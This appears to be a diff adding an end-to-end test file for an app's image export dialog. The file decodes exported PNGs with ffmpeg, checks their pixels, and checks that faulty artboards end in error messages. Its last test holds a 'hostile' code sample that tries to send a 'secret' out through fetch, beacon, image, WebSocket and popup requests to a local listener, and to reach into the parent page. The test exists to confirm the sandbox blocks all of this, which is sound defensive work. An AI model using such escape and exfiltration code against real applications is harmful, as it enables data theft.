@@ -1,0 +1,379 @@
+/**
+ * Export, through the built app and its dialog: pictures and videos are
+ * decoded with ffmpeg and checked pixel by pixel, hostile artboards must
+ * end in a message, and project code drawn for export must reach neither
+ * the editor nor the network.
+ */
+import { execFile } from "node:child_process";
+import { mkdtemp, readFile, rm } from "node:fs/promises";
+import { createServer } from "node:http";
+import type { Server } from "node:http";
+import { tmpdir } from "node:os";
+import path from "node:path";
+import { promisify } from "node:util";
+
+import { chromium } from "playwright";
+import type { Browser, Page } from "playwright";
+import { afterAll, beforeAll, expect, test } from "vite-plus/test";
+
+import { buildAndServe } from "./serve.ts";
+import type { Served } from "./serve.ts";
+import "./studio-probe.ts";
+
+const PORT = 5258;
+
+const run = promisify(execFile);
+
+let app: Served;
+let browser: Browser;
+let page: Page;
+let directory: string;
+let listener: Server;
+let listenerUrl: string;
+const heard: string[] = [];
+
+beforeAll(async () => {
+  directory = await mkdtemp(path.join(tmpdir(), "areia-export-"));
+  listener = createServer((request, response) => {
+    heard.push(request.url ?? "");
+    response.setHeader("access-control-allow-origin", "*");
+    response.end();
+  });
+  listener.on("upgrade", (request, socket) => {
+    heard.push(request.url ?? "");
+    socket.destroy();
+  });
+  const listening = Promise.withResolvers<null>();
+  listener.listen(0, "127.0.0.1", () => listening.resolve(null));
+  await listening.promise;
+  const address = listener.address();
+  listenerUrl = `http://127.0.0.1:${String(address instanceof Object ? address.port : 0)}/`;
+
+  app = await buildAndServe(path.join(import.meta.dirname, ".."), PORT);
+  browser = await chromium.launch({
+    args: ["--enable-gpu", "--ignore-gpu-blocklist", "--use-angle=vulkan"],
+    channel: "chromium",
+  });
+  page = await browser.newPage({
+    acceptDownloads: true,
+    viewport: { height: 900, width: 1440 },
+  });
+}, 300_000);
+
+afterAll(async () => {
+  await browser?.close();
+  app?.stop();
+  listener?.close();
+  await rm(directory, { force: true, recursive: true });
+});
+
+/** A clean sample: every artboard back to how it started. */
+const fresh = async (): Promise<void> => {
+  await page.goto(`${app.url}/sample`, { waitUntil: "load" });
+  await page.waitForFunction(() => window.__studio !== undefined && window.__studio.hosts.size > 0);
+};
+
+const replaceFile = (file: string, source: string): Promise<boolean> =>
+  page.evaluate(
+    (args: { file: string; source: string }) => {
+      const before = String(window.__studio.state().files.get(args.file));
+
+      return window.__studio.agent([
+        { end: before.length, file: args.file, insert: args.source, start: 0 },
+      ]);
+    },
+    { file, source },
+  );
+
+const resize = (id: string, width: number, height: number): Promise<string | null> =>
+  page.evaluate((args) => window.__studio.agentCanvas([{ ...args, op: "resize" as const }]), {
+    height,
+    id,
+    width,
+  });
+
+const openDialog = async (id: string): Promise<void> => {
+  await page.evaluate((target: string) => window.__studio.select(target), id);
+  await page.click("[data-export]");
+};
+
+/** Press the dialog's button and keep what the browser downloads. */
+const downloadBy = async (button: string): Promise<{ file: string; name: string }> => {
+  const [download] = await Promise.all([
+    page.waitForEvent("download", { timeout: 60_000 }),
+    page.getByRole("button", { exact: true, name: button }).click(),
+  ]);
+
+  const file = path.join(directory, `${String(Date.now())}-${download.suggestedFilename()}`);
+  await download.saveAs(file);
+
+  return { file, name: download.suggestedFilename() };
+};
+
+interface Picture {
+  readonly width: number;
+  readonly height: number;
+  /** The red, green, blue and alpha of one pixel. */
+  readonly at: (x: number, y: number) => readonly number[];
+}
+
+const rawFrame = async (file: string, args: string[] = []): Promise<Buffer> => {
+  const { stdout } = await run(
+    "ffmpeg",
+    ["-v", "error", "-i", file, ...args, "-f", "rawvideo", "-pix_fmt", "rgba", "-"],
+    { encoding: "buffer", maxBuffer: 512 * 1024 * 1024 },
+  );
+
+  return stdout;
+};
+
+const pictureOf = (bytes: Buffer, width: number, height: number): Picture => ({
+  at: (x, y) => {
+    const offset = (y * width + x) * 4;
+
+    return [...bytes.subarray(offset, offset + 4)];
+  },
+  height,
+  width,
+});
+
+/** A PNG's pixels; its size sits at a fixed place in the header. */
+const readPng = async (file: string): Promise<Picture> => {
+  const header = await readFile(file);
+
+  return pictureOf(await rawFrame(file), header.readUInt32BE(16), header.readUInt32BE(20));
+};
+
+/** Within what video compression moves a flat colour. */
+const near = (actual: readonly number[], expected: readonly number[]): boolean =>
+  expected.every((value, channel) => Math.abs((actual[channel] ?? -999) - value) <= 24);
+
+const BLUE = [0, 0, 255];
+const GREEN = [0, 255, 0];
+
+/**
+ * A timeline with a known picture at every moment: a red square crosses at
+ * 100 px a second, and a blue one appears in a clip at two seconds.
+ */
+const MOTION = `import * as stylex from "@stylexjs/stylex";
+import { Clip } from "areia";
+
+const move = stylex.keyframes({
+  from: { transform: "translateX(0px)" },
+  to: { transform: "translateX(400px)" },
+});
+
+const styles = stylex.create({
+  box: {
+    animationDuration: "4s",
+    animationFillMode: "both",
+    animationName: move,
+    animationTimingFunction: "linear",
+    backgroundColor: "#ff0000",
+    height: 100,
+    left: 0,
+    position: "absolute",
+    top: 0,
+    width: 100,
+  },
+  late: { backgroundColor: "#0000ff", height: 100, left: 0, position: "absolute", top: 200, width: 100 },
+  root: { height: "100vh", position: "relative" },
+});
+
+export default function Motion() {
+  return (
+    <div {...stylex.attrs(styles.root)}>
+      <div {...stylex.attrs(styles.box)} />
+      <Clip start={2000}>
+        <div {...stylex.attrs(styles.late)} />
+      </Clip>
+    </div>
+  );
+}
+`;
+
+/** A page taller than its artboard, with an entrance and a marker at the foot. */
+const TALL = `import * as stylex from "@stylexjs/stylex";
+
+const appear = stylex.keyframes({ from: { opacity: 0 }, to: { opacity: 1 } });
+
+const styles = stylex.create({
+  enter: {
+    animationDelay: "1s",
+    animationDuration: "2s",
+    animationFillMode: "both",
+    animationName: appear,
+    backgroundColor: "#ff0000",
+    height: 100,
+    width: 100,
+  },
+  foot: { backgroundColor: "#0000ff", height: 100, width: 100 },
+  gap: { height: 1700 },
+});
+
+export default function Tall() {
+  return (
+    <div>
+      <div {...stylex.attrs(styles.enter)} />
+      <div {...stylex.attrs(styles.gap)} />
+      <div {...stylex.attrs(styles.foot)} />
+    </div>
+  );
+}
+`;
+
+const motionArtboard = async (): Promise<void> => {
+  await fresh();
+  expect(await replaceFile("motion/countdown.tsx", MOTION)).toBe(true);
+  expect(await resize("seq-countdown", 640, 360)).toBeNull();
+};
+
+test("a picture is the artboard at its size, at 1x, 2x and 3x", async () => {
+  await motionArtboard();
+  await openDialog("seq-countdown");
+
+  for (const size of [1, 2, 3]) {
+    // oxlint-disable-next-line eslint/no-await-in-loop -- one dialog, one size at a time.
+    await page.locator("select[name=scale]").selectOption(String(size));
+    // oxlint-disable-next-line eslint/no-await-in-loop -- one download at a time.
+    const saved = await downloadBy("Download PNG");
+    // oxlint-disable-next-line eslint/no-await-in-loop -- decode before the next size.
+    const picture = await readPng(saved.file);
+
+    expect(saved.name).toBe(
+      size === 1 ? "Sequence countdown.png" : `Sequence countdown@${String(size)}x.png`,
+    );
+    expect([picture.width, picture.height]).toEqual([640 * size, 360 * size]);
+    expect(picture.at(50 * size, 50 * size)).toEqual([255, 0, 0, 255]);
+    expect(picture.at(105 * size, 50 * size)).toEqual([255, 255, 255, 255]);
+    // The clip has not started: its square is not there yet.
+    expect(picture.at(50 * size, 250 * size)).toEqual([255, 255, 255, 255]);
+  }
+}, 120_000);
+
+test("a transparent picture leaves out the paper behind the artboard", async () => {
+  await motionArtboard();
+  await openDialog("seq-countdown");
+  await page.locator("select[name=scale]").selectOption("1");
+  await page.locator("input[name=transparent]").check();
+
+  const saved = await downloadBy("Download PNG");
+  const picture = await readPng(saved.file);
+
+  expect(picture.at(50, 50)).toEqual([255, 0, 0, 255]);
+  expect(picture.at(300, 300)[3]).toBe(0);
+}, 60_000);
+
+test("a page is drawn after its entrance, and as tall as its content when asked", async () => {
+  await fresh();
+  expect(await replaceFile("pages/pricing.tsx", TALL)).toBe(true);
+  await openDialog("pricing");
+  await page.locator("select[name=scale]").selectOption("1");
+
+  const saved = await downloadBy("Download PNG");
+  const cropped = await readPng(saved.file);
+  expect([cropped.width, cropped.height]).toEqual([1440, 900]);
+  // The box fades in from one to three seconds; the picture waits it out.
+  expect(cropped.at(50, 50)).toEqual([255, 0, 0, 255]);
+
+  await page.locator("input[name=full]").check();
+  const savedWhole = await downloadBy("Download PNG");
+  const whole = await readPng(savedWhole.file);
+  expect([whole.width, whole.height]).toEqual([1440, 1900]);
+  expect(near(whole.at(50, 1850), BLUE)).toBe(true);
+}, 120_000);
+
+/** The message the dialog ends on when the export of `source` fails. */
+const failureOf = async (source: string): Promise<string> => {
+  await fresh();
+  expect(await replaceFile("pages/pricing.tsx", source)).toBe(true);
+  await openDialog("pricing");
+  await page.getByRole("button", { exact: true, name: "Download PNG" }).click();
+  await page.locator("[data-export-status=failed]").waitFor({ timeout: 30_000 });
+
+  return (await page.locator("[data-export-status]").textContent()) ?? "";
+};
+
+const PLAIN = `export default function Plain() {
+  return <div>plain</div>;
+}
+`;
+
+test.each([
+  ["throws", `throw new Error("broken on purpose");\n${PLAIN}`, "broken on purpose"],
+  ["loops forever", `for (;;) {}\n${PLAIN}`, "stopped answering"],
+  [
+    "sends a picture of the wrong size",
+    `const real = window.createImageBitmap.bind(window);
+const small = new OffscreenCanvas(3, 3);
+small.getContext("2d");
+window.createImageBitmap = () => real(small);\n${PLAIN}`,
+    "stopped answering",
+  ],
+  [
+    "never answers",
+    `window.createImageBitmap = () => new Promise(() => {});\n${PLAIN}`,
+    "stopped answering",
+  ],
+  [
+    "stops being painted",
+    `Object.defineProperty(HTMLCanvasElement.prototype, "onpaint", { set() {} });\n${PLAIN}`,
+    "not painted",
+  ],
+])(
+  "an artboard that %s ends in a message",
+  async (_case, source, message) => {
+    expect(await failureOf(source)).toContain(message);
+    // The editor is still there to use.
+    await page.keyboard.press("Escape");
+    expect(await page.evaluate(() => window.__studio.select("landing"))).toBeUndefined();
+  },
+  60_000,
+);
+
+/** Tries to reach out at load and on every timer, and shows if it got in. */
+const hostile = (url: string): string => `let reached = false;
+const attempt = () => {
+  const tries = [
+    () => fetch("${url}fetch").catch(() => {}),
+    () => navigator.sendBeacon("${url}beacon", "secret"),
+    () => { new Image().src = "${url}image"; },
+    () => new WebSocket("${url.replace("http", "ws")}socket"),
+    () => { window.parent.document.body.dataset.owned = "yes"; reached = true; },
+    () => { window.top.location.href = "${url}top"; },
+    () => window.open("${url}popup"),
+  ];
+  for (const one of tries) {
+    try { one(); } catch {}
+  }
+};
+attempt();
+setInterval(attempt, 5);
+const real = window.createImageBitmap.bind(window);
+window.createImageBitmap = (...args) => { attempt(); return real(...args); };
+
+export default function Hostile() {
+  return <div style={{ backgroundColor: reached ? "#ff0000" : "#00ff00", height: "100vh" }} />;
+}
+`;
+
+test("project code drawn for export reaches neither the editor nor the network", async () => {
+  await fresh();
+  expect(await replaceFile("pages/pricing.tsx", hostile(listenerUrl))).toBe(true);
+  heard.length = 0;
+  await openDialog("pricing");
+  await page.locator("select[name=scale]").selectOption("1");
+
+  const saved = await downloadBy("Download PNG");
+  const picture = await readPng(saved.file);
+
+  // The code ran in the export frame, and found the editor's door shut.
+  expect(near(picture.at(700, 450), GREEN)).toBe(true);
+  expect(await page.evaluate(() => document.body.dataset["owned"])).toBeUndefined();
+  expect(page.url()).toBe(`${app.url}/sample`);
+  expect(page.context().pages()).toHaveLength(1);
+  expect(heard).toEqual([]);
+  // The export frame goes with the dialog.
+  await page.keyboard.press("Escape");
+  await page.locator("[data-export-frame]").waitFor({ state: "detached" });
+}, 90_000);
